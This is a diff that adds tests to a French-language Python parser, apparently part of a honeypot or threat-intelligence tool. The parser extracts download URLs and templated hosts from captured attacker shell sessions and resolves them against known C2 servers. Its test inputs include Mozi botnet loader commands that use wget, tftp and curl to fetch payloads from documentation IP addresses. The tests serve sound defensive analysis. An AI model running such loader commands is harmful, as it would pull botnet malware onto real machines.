@@ -75,3 +75,23 @@ def test_chemin_complet_sans_requete_dans_la_liste():
     u = ps.urls_de_session(["cd /tmp; wget http://198.51.100.7/rep/Mozi.m?x=1; tftp -g -r bins.sh 198.51.100.8"])
     assert {"schema": "http", "hote": "198.51.100.7", "port": 80, "nom": "Mozi.m", "chemin": "/rep/Mozi.m"} in u
     assert {"schema": "tftp", "hote": "198.51.100.8", "port": 69, "nom": "bins.sh", "chemin": "/bins.sh"} in u
+
+
+def test_noms_gabarits_hote_non_litteral():
+    """#4666 : chargeurs à hôte-gabarit — le NOM du chemin est littéral, l'hôte ne l'est pas."""
+    g = passage.noms_gabarits([
+        "wget http://%s:%d/Mozi.m", "tftp -r arm7 ${HOST}", "curl http://198.51.100.7/litteral.sh"])
+    assert ("http", 80, "Mozi.m") in g
+    # un hôte littéral n'est PAS un gabarit (traité par urls_de_session)
+    assert all(nom != "litteral.sh" for _, _, nom in g)
+
+
+def test_urls_de_session_resout_gabarits_vers_c2_connus():
+    """#4666 : « wget http://%s:%d/Mozi.m » résolu vers chaque C2 connu (host:port)."""
+    u = passage.urls_de_session(["wget http://%s:%d/Mozi.m"], c2_connus=["198.51.100.7:8080"])
+    assert {"schema": "http", "hote": "198.51.100.7", "port": 8080, "nom": "Mozi.m", "chemin": "/Mozi.m"} in u
+
+
+def test_urls_de_session_gabarit_sans_c2_connu_ne_produit_rien():
+    assert passage.urls_de_session(["wget http://%s:%d/Mozi.m"]) == []
+    assert passage.urls_de_session(["wget http://%s:%d/Mozi.m"], c2_connus=[]) == []
